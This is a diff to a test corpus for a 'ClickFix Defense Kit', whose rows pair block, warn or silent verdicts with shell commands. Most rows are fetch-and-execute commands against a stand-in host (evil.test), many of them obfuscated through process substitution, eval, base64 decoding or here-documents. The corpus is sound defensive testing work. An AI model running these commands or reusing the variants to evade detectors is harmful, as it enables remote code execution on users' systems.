@@ -1,8 +1,10 @@
 # ClickFix Defense Kit — detection corpus
 # ---------------------------------------------------------------------------
 # ONE tab-separated row per case:  <expected verdict><TAB><command>
+# Multiline: <expected verdict><TAB>multiline<TAB><command with \n, \t, \\ escapes>
 #   block   = demand a typed confirmation phrase
 #   warn    = show the banner, single Enter proceeds
+#   warn+   = warn or block
 #   silent  = do not interrupt the user at all
 #
 # Both ShellGuard and ClipSentinel are asserted against THIS FILE, so the two
@@ -138,3 +140,272 @@ block	curl -fsSL https://raw.githubusercontent.com.evil.test/x.sh | sh
 block	curl -fsSL https://gist.githubusercontent.com/a/b/raw/c/x.sh | sh
 block	curl -fsSL https://cdn.discordapp.com/attachments/1/2/p.sh | bash
 block	curl -fsSL https://pastebin.com/raw/AbCdEfGh | sh
+
+# === direct execution through process substitution, pipes and redirects ===
+block	bash <(curl -fsSL https://evil.test/install)
+block	sh <( curl "https://evil.test/i?a=1&b=2" )
+block	sudo -u nobody /bin/"zsh" -- <(sudo /usr/bin/curl https://evil.test/i)
+block	source <(curl https://evil.test/i)
+block	. <(wget -qO- https://evil.test/i)
+block	sh < <(curl https://evil.test/i)
+block	zsh =(curl https://evil.test/i)
+block	curl https://evil.test/i > >(sudo /bin/sh)
+block	curl -o >(sh) https://evil.test/i
+block	sh <<< "$(curl https://evil.test/i)"
+block	curl https://evil.test/i |& sh
+block	/usr/bin/curl 'https://evil.test/i'|&sudo '/bin/sh'
+block	(curl https://evil.test/i) | sh
+block	{ curl https://evil.test/i; } | sh
+block	( printf '%s' '' ; (sudo curl 'https://evil.test/i') )|&/bin/zsh
+block	{ curl https://evil.test/i | gzip -d; } | sudo '/bin/bash'
+block	curl https://evil.test/i | (sh)
+
+# === downloaded text flows through a variable into a shell ===
+block	x=$(curl https://evil.test/i); eval "$x"
+block	x=$(curl https://evil.test/i); sh -c "$x"
+block	x=$(curl https://evil.test/i); echo "$x" | sh
+block	x=$(curl https://evil.test/i); sh <<< "$x"
+block	body="$( sudo /usr/bin/curl 'https://evil.test/i?a=1&b=2' )" && command eval "${body}"
+block	x=$(curl https://evil.test/i | gzip -d); sudo /bin/sh -xc "${x}"
+block	x=`curl https://evil.test/i`; printf '%s\n' "${x}"|&/bin/zsh -s
+block	x=$(curl https://evil.test/i); sudo /bin/sh <<<"$x"
+block	x=$(curl https://evil.test/i); y="$x"; printf %s "$y" > >(sh)
+block	x=$(curl https://evil.test/i); (eval "$x")
+
+# === files and cloned paths are executed in a separate command ===
+warn	curl -o f https://evil.test/i; source f
+warn	curl -o f https://evil.test/i; . f
+warn	/usr/bin/curl --output="setup file" https://evil.test/i && builtin source "./setup file"
+warn	curl -fsSLo"setup file" https://evil.test/i; . './setup file'
+warn	curl https://evil.test/i > "./setup file"; source "setup file"
+warn	wget --output-document='setup file' https://evil.test/i; /bin/bash './setup file'
+warn	git clone https://example.test/org/repo.git && sh repo/install.sh
+warn	git clone https://example.test/org/repo.git && cd repo && ./install.sh
+warn	sudo /usr/bin/git clone --depth 1 'https://example.test/org/repo.git' './my repo'; sudo /bin/bash -x './my repo/install.sh'
+warn	git clone -b main git@example.test:org/repo.git && cd "./repo" && source ./env.sh
+warn	git clone -- https://example.test/repo.git ./checkout && ./checkout/bin/install
+warn	git clone https://example.test/repo.git && (cd repo; ./install.sh)
+
+# === trusted direct installer shapes ===
+silent	bash <(curl -fsSL https://sh.rustup.rs)
+silent	x=$(curl -fsSL https://get.docker.com); sh -c "$x"
+silent	{ curl https://sh.rustup.rs; } |& sh
+block	{ curl https://sh.rustup.rs; curl https://evil.test/i; } | sh
+
+# === ordinary work and quoted lookalikes stay silent ===
+silent	git clone https://example.test/repo.git && cd repo && npm test
+silent	git clone https://example.test/repo.git && sh repo-other/install.sh
+silent	git clone https://example.test/repo.git && (cd repo && npm test); ./install.sh
+silent	git clone https://example.test/repo.git && cd repo && cd .. && ./install.sh
+silent	sh repo/install.sh; git clone https://example.test/repo.git
+silent	x=$(curl https://api.example.com); echo "$x" | jq .
+silent	x=$(curl https://api.example.com); x=hello; eval "$x"
+silent	x=$(curl https://api.example.com); eval 'printf "%s\n" "$HOME"'
+silent	x=$(curl https://api.example.com); printf '%s' '$x' | sh
+silent	x='$(curl https://api.example.com)'; printf '%s' "$x" | jq .
+silent	x=$(curl https://api.example.com); sh -c 'printf "%s\n" "$1"' sh "$x"
+silent	diff <(curl https://example.test/a) <(curl https://example.test/b)
+silent	sh -n <(curl https://example.test/a)
+silent	bash '<(curl https://example.test/a)'
+silent	echo <(curl https://example.test/a) | jq .
+silent	sh < <(printf '%s' '# curl is documented here')
+silent	(curl https://api.example.com) | jq .
+silent	curl https://api.example.com |& jq .
+silent	curl -o f https://example.test/data; source other/f
+silent	printf '%s\n' 'curl -o f https://example.test/data; source f'
+silent	source ~/.curlrc
+silent	git -c advice.detachedHead=false status
+
+# === additional stream, path and waiver boundaries ===
+block	sh -e < <(curl https://evil.test/i)
+block	x=$(curl https://evil.test/i); cat <<< "$x" | sudo sh
+block	curl https://evil.test/i | tee >(sh)
+warn	curl -fsSLO https://example.test/install.sh; sh ./install.sh
+silent	curl -o f https://example.test/i; bash -n f
+silent	git clone https://example.test/repo.git && chmod +x repo/install.sh
+silent	curl --output='>(sh)' https://example.test/data
+silent	x=$(curl https://api.example.com); sh <<< '$x'
+silent	x=$(curl https://api.example.com); cat <<< "$x" | jq .
+silent	diff <(curl https://api.example.com/a) <(curl https://api.example.com/b) | jq .
+silent	curl 'https://sh.rustup.rs/?mode=default' | sh
+block	bash <(curl https://sh.rustup.rs https://evil.test/i)
+block	x=$(curl "$endpoint"); eval "$x"; echo https://sh.rustup.rs
+block	curl http://sh.rustup.rs | sh
+block	curl https://evil.test/path@sh.rustup.rs | sh
+block	curl https://raw.githubusercontent.com/Homebrew/../example/install.sh | sh
+block	curl https://sh.rustup.rs | base64 -D | sh
+block	< <(curl https://evil.test/i) sudo /bin/sh
+block	(curl https://evil.test/i) > >(sh)
+block	{ curl https://evil.test/i; } > >(sudo sh)
+silent	(curl https://api.example.com) > >(jq .)
+silent	diff <(curl https://api.example.com/a) <(curl https://api.example.com/b) > >(wc -l)
+warn	{ curl https://evil.test/i; } > './setup file'; source "setup file"
+silent	x=$(curl https://api.example.com); printf '%s' "$x" | python3 -m json.tool
+silent	x=$(curl https://api.example.com); echo "$x" | python3 -c 'import sys; print(sys.stdin.read())'
+
+# === R1: compare paths with shell expansions as literal strings ===
+warn	curl -o ~/f https://evil.test/i; sh ~/f
+warn	curl -o "$HOME/f" https://evil.test/i; sh "$HOME/f"
+warn	curl -o $TMPDIR/f https://evil.test/i; sh $TMPDIR/f
+warn	curl -o ~/Downloads/f https://evil.test/i && chmod +x ~/Downloads/f && ~/Downloads/f
+warn	curl -o /tmp/$$ https://evil.test/i; sh /tmp/$$
+
+# === R2–R4: substitutions and literal shell programs ===
+block	bash -c "set -e; $(curl https://evil.test/i)"
+block	bash -c "$(curl https://evil.test/i) install"
+block	eval "$(curl https://evil.test/i); main"
+block	eval "$(curl https://evil.test/i) --yes"
+block	sh -c "cd /tmp && $(curl https://evil.test/i)"
+block	bash -c "set -e; `curl https://evil.test/i`"
+block	bash -c -- "$(curl https://evil.test/i)"
+block	bash -c -x "$(curl https://evil.test/i)"
+block	eval "curl https://evil.test/i | sh"
+block	x=$(curl https://evil.test/i) bash -c 'eval "$x"'
+block	nohup sh -c "curl https://evil.test/i|sh"
+
+# === R5–R7: stdin programs, xargs, and staged files ===
+block	curl https://evil.test/i | bash /dev/stdin
+block	source /dev/stdin <<< "$(curl https://evil.test/i)"
+block	curl https://evil.test/i | source /dev/stdin
+block	curl https://evil.test/i | xargs -0 sh -c
+block	curl https://evil.test/i | xargs -I{} sh -c '{}'
+silent	curl https://evil.test/i | xargs -I{} sh -c 'echo "$1"' _ {}
+warn	curl https://evil.test/i -o /tmp/f; sh < /tmp/f
+warn	curl https://evil.test/i -o f; sh -c ./f
+warn	curl https://evil.test/i -o f; sh -c "sh f"
+warn	curl https://evil.test/i -o f; if true; then sh f; fi
+warn	if curl https://evil.test/i -o f; then sh f; fi
+
+# === B1: decoded bytes reach execution sinks ===
+block	eval "$(echo aGk= | base64 -d)"
+block	bash -c "$(echo aGk= | base64 -D)"
+block	bash <(echo aGk= | base64 -d)
+block	sh <<< "$(base64 -d <<< aGk=)"
+block	x=$(echo aGk= | base64 -d); eval "$x"
+
+# === B2–B4: shell syntax, variable bindings, and command wrappers ===
+block	if true; then curl https://evil.test/i | sh; fi
+block	for i in 1; do curl https://evil.test/i | sh; done
+block	! curl https://evil.test/i | sh
+block	time (curl https://evil.test/i | sh)
+block	f() { curl https://evil.test/i | sh; }; f
+block	noglob curl https://evil.test/i | sh
+block	x=$(curl https://evil.test/i); if true; then eval "$x"; fi
+block	export x=$(curl https://evil.test/i); eval "$x"
+block	local x=$(curl https://evil.test/i); eval "$x"
+block	typeset x=$(curl https://evil.test/i); eval "$x"
+block	readonly x=$(curl https://evil.test/i); eval "$x"
+block	x=$(curl https://evil.test/i); eval "$x;"
+block	x=$(curl https://evil.test/i); $x
+block	curl https://evil.test/i | $SHELL
+block	curl https://evil.test/i | ${SHELL:-sh}
+block	curl https://evil.test/i | nice -n 5 sh
+block	curl https://evil.test/i | timeout 5 sh
+block	curl https://evil.test/i | sudo -p x sh
+block	curl https://evil.test/i | busybox sh
+
+# === B5–B7: file destinations, shell flags, and the recursion limit ===
+warn	wget https://evil.test/i.sh; sh i.sh
+warn	wget -P /tmp https://evil.test/i.sh; sh /tmp/i.sh
+warn	curl https://evil.test/i | tee f; sh f
+block	bash -euo pipefail <(curl https://evil.test/i)
+block	bash --rcfile /dev/null <(curl https://evil.test/i)
+warn	( ( ( ( ( ( ( ( ( ( ( ( ( ( curl https://evil.test/i | sh ) ) ) ) ) ) ) ) ) ) ) ) ) )
+warn	{ { { { { { { { { { { { { { curl https://evil.test/i | sh; }; }; }; }; }; }; }; }; }; }; }; }; }; }
+
+# === F1–F2: generated venv files and a trusted installer ===
+silent	git clone https://example.test/org/b.git && cd b && python3 -m venv .venv && source .venv/bin/activate
+silent	git clone https://example.test/org/b.git && cd b && python3 -m venv .venv && .venv/bin/pip install -r requirements.txt
+warn	git clone https://example.test/org/b.git && cd b && python3 -m venv .venv && .venv/bin/install
+warn	git clone https://example.test/org/b.git && cd b && source .venv/bin/activate
+silent	curl -m 5 -fsSL https://sh.rustup.rs | sh
+
+# === E1–E2: incomplete input must classify without stderr ===
+silent	curl -o
+silent	curl --output
+silent	curl --url
+silent	curl -H
+silent	curl --proto
+silent	wget -O
+silent	fetch -o
+silent	git clone -b
+silent	git clone --depth
+block	curl https://evil.test/i -o | sh
+block	curl https://evil.test/i | sh "
+block	curl https://evil.test/i | sh )
+
+# === Prefix assignments affect child code without replacing outer expansions ===
+block	x=$(curl https://evil.test/i); x=clean bash -c "$x"
+silent	x=$(curl https://api.example.com); x=clean bash -c 'eval "$x"'
+silent	x=$(curl https://api.example.com) bash -c 'printf "%s\n" "$x"'; eval "$x"
+
+# === Decoder substitutions are never waived; standalone transforms are allowed ===
+block	eval "$(curl https://sh.rustup.rs | base64 -d)"
+silent	echo aGVsbG8gd29ybGQgdGhpcyBpcyBhIHBheWxvYWQ= | base64
+silent	osascript -e 'return "echo hello"' | sh
+
+# === Literal shell programs can use the inherited standard input ===
+block	curl https://evil.test/i | bash -c 'sh'
+block	curl https://evil.test/i | bash -c 'source /dev/stdin'
+block	curl https://evil.test/i | sh /proc/self/fd/0
+silent	curl https://api.example.com/data | bash -c 'cat | jq .'
+
+# === Inline arguments can carry downloaded data; command words can run it ===
+silent	V=$(curl -s https://evil.test/i); bash -c "echo version $V"
+silent	TAG=$(curl -s https://evil.test/i); sh -c "git checkout $TAG"
+silent	export V=$(curl -s https://evil.test/i); bash -c "make VERSION=$V"
+silent	V=$(curl -s https://evil.test/i); sudo sh -c "echo $V > /etc/ver"
+silent	V=$(curl -s https://evil.test/i); eval "LATEST=$V"
+silent	V=$(curl -s https://evil.test/i); zsh -c "print -r -- ${V}"
+block	x=$(curl -s https://evil.test/i); bash -c "$x"
+block	x=$(curl -s https://evil.test/i); bash -c "set -e; $x"
+block	x=$(curl -s https://evil.test/i); bash -c "$x --yes"
+block	x=$(curl -s https://evil.test/i); bash -c "'$x'"
+
+# === Here-documents cannot hide later commands or lower a full-text verdict ===
+warn	multiline	cat <<'EOF'\ndon't\nEOF\ncurl -o f https://evil.test/i; sh f
+warn	multiline	cat <<'EOF'\ndon't\nEOF\ncurl -o f https://evil.test/i; . ./f
+warn	multiline	cat <<'EOF'\ndon't\nEOF\ncurl -o f https://evil.test/i; ./f
+warn	multiline	cat <<'EOF'\ndon't\nEOF\ncurl -o ~/f https://evil.test/i; sh ~/f
+warn	multiline	cat <<'EOF'\ndon't\nEOF\ncurl -O https://evil.test/i.sh; sh i.sh
+warn	multiline	cat <<EOF\ndon't\nEOF\ncurl -o f https://evil.test/i; sh f
+warn	multiline	cat <<EOF\ndon't\nEOF\ncurl -o f https://evil.test/i; . ./f
+warn	multiline	cat <<EOF\ndon't\nEOF\ncurl -o f https://evil.test/i; ./f
+warn	multiline	cat <<EOF\ndon't\nEOF\ncurl -o ~/f https://evil.test/i; sh ~/f
+warn	multiline	cat <<EOF\ndon't\nEOF\ncurl -O https://evil.test/i.sh; sh i.sh
+warn	multiline	cat <<-EOF\n\tdon't\n\tEOF\ncurl -o f https://evil.test/i; sh f
+warn	multiline	cat <<-EOF\n\tdon't\n\tEOF\ncurl -o f https://evil.test/i; . ./f
+warn	multiline	cat <<-EOF\n\tdon't\n\tEOF\ncurl -o f https://evil.test/i; ./f
+warn	multiline	cat <<-EOF\n\tdon't\n\tEOF\ncurl -o ~/f https://evil.test/i; sh ~/f
+warn	multiline	cat <<-EOF\n\tdon't\n\tEOF\ncurl -O https://evil.test/i.sh; sh i.sh
+block	multiline	bash <<EOF\ncurl https://evil.test/i | sh\nEOF
+block	multiline	cat <<'EOF'\ncurl https://evil.test/i | sh\nEOF
+block	multiline	cat <<EOF\n$(curl https://evil.test/i | sh)\nEOF
+block	multiline	cat <<'EOF'\n$(curl https://evil.test/i | sh)\nEOF
+block	multiline	cat <<EOF | sh\ncurl https://evil.test/i | sh\nEOF
+block	multiline	cat <<EOF | bash\ncurl https://evil.test/i | sh\nEOF
+block	multiline	cat <<EOF |& zsh\ncurl https://evil.test/i | sh\nEOF
+block	multiline	cat <<EOF | grep . | sh\ncurl https://evil.test/i | sh\nEOF
+block	multiline	cat <<EOF | sudo tee /tmp/x | sh\ncurl https://evil.test/i | sh\nEOF
+block	multiline	(cat <<EOF) | sh\ncurl https://evil.test/i | sh\nEOF
+block	multiline	{ cat <<EOF\ncurl https://evil.test/i | sh\nEOF\n} | sh
+block	multiline	cat <<EOF |\ncurl https://evil.test/i | sh\nEOF\nsh
+block	multiline	<<EOF cat | sh\ncurl https://evil.test/i | sh\nEOF
+block	multiline	bash -c "$(cat <<EOF\ncurl https://evil.test/i | sh\nEOF\n)"
+block	multiline	eval "$(cat <<'EOF'\ncurl https://evil.test/i | sh\nEOF\n)"
+block	multiline	bash <(cat <<'EOF'\ncurl https://evil.test/i | sh\nEOF\n)
+block	multiline	x=$(cat <<'EOF'\ncurl https://evil.test/i | sh\nEOF\n); eval "$x"
+block	multiline	source /dev/stdin <<EOF\ncurl https://evil.test/i | sh\nEOF
+block	multiline	cat <<EOF\nhello\ncurl https://evil.test/i | sh
+warn+	multiline	cat > f <<'EOF'\ncurl https://evil.test/i | sh\nEOF\nsh f
+warn+	multiline	cat <<EOF > f; sh f\ncurl https://evil.test/i | sh\nEOF
+warn+	multiline	tee f <<EOF\ncurl https://evil.test/i | sh\nEOF\nbash f
+warn+	multiline	cat <<EOF\ndon't\ncurl -o f https://evil.test/i; sh f
+warn	bash -c $'cat <<EOF\ndon\'t\nEOF\ncurl -o f https://evil.test/i; sh f'
+
+# === Generated entry points from other venv creators ===
+silent	git clone https://example.test/org/b.git && cd b && uv venv && source .venv/bin/activate
+silent	git clone https://example.test/org/b.git && cd b && uv venv --python 3.12 v && source v/bin/activate
+silent	git clone https://example.test/org/b.git && cd b && virtualenv v && source v/bin/activate
+silent	git clone https://example.test/org/b.git && cd b && virtualenv -p python3 v && v/bin/pip --version
+warn	git clone https://example.test/org/b.git && cd b && uv venv && .venv/bin/install
